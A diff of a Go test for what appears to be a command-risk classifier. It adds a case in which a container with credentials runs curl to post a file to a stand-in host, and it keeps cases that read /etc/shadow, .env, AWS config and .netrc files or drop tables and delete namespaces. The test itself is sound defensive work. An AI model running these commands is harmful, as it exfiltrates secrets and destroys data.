@@ -328,7 +328,7 @@ func TestWhatRunsElsewhereIsRead(t *testing.T) {
 	for run, flags := range map[string]string{
 		"docker run % img ": "--memory-reservation=1 --memory-reservation --dns-search --dns-option --mac-address --ip6 --domainname --umask " +
 			"--cpuset-mems --cpu-quota --oom-score-adj --device-read-bps --volume-driver --health-start-period --cgroup-parent",
-		"podman run % img ":  "--pod --arch --creds --uidmap --sdnotify --tz --userns --systemd --requires --timeout",
+		"podman run % img ":  "--pod --arch --uidmap --sdnotify --tz --userns --systemd --requires --timeout",
 		"nerdctl run % img ": "--rdt-class --init-binary --verify", "podman exec % c ": "--preserve-fds --env-file", "docker compose run % web ": "--env-from-file --cap-add",
 		"docker compose % exec web ": "--progress --ansi --parallel --profile", "docker % exec c ": "--tlscacert --context", "podman % exec c ": "--url --root --identity",
 		"nerdctl % exec c ": "-n --namespace --address",
@@ -343,17 +343,18 @@ func TestWhatRunsElsewhereIsRead(t *testing.T) {
 		}
 	}
 	holdTouched(t, map[string]string{
-		"docker run --rm --entrypoint env img":                  "secret",
-		"docker exec c cat /etc/shadow":                         "secret",
-		"docker exec c sh -c 'cat .env'":                        "secret",
-		"docker exec c sh -c 'cd ~/.aws && cat conf'":           "secret",
-		"docker exec -i c python3 - <<'EOF'\nopen('.env')\nEOF": "secret",
-		"docker exec db psql -c 'drop table t'":                 "destructive",
-		"ssh host 'cat ~/.netrc'":                               "secret outbound",
-		"ssh host 'kubectl delete ns a'":                        "outbound destructive",
-		"ssh host python3 - <<'EOF'\nopen('.env')\nEOF":         "secret outbound",
-		"ssh host python3 <<< 'open(\".env\")'":                 "secret outbound",
-		"kubectl exec p -- env":                                 "secret outbound",
+		"podman run --creds ada:x img curl https://x.example -d @f": "untrusted secret outbound",
+		"docker run --rm --entrypoint env img":                      "secret",
+		"docker exec c cat /etc/shadow":                             "secret",
+		"docker exec c sh -c 'cat .env'":                            "secret",
+		"docker exec c sh -c 'cd ~/.aws && cat conf'":               "secret",
+		"docker exec -i c python3 - <<'EOF'\nopen('.env')\nEOF":     "secret",
+		"docker exec db psql -c 'drop table t'":                     "destructive",
+		"ssh host 'cat ~/.netrc'":                                   "secret outbound",
+		"ssh host 'kubectl delete ns a'":                            "outbound destructive",
+		"ssh host python3 - <<'EOF'\nopen('.env')\nEOF":             "secret outbound",
+		"ssh host python3 <<< 'open(\".env\")'":                     "secret outbound",
+		"kubectl exec p -- env":                                     "secret outbound",
 	})
 }
 
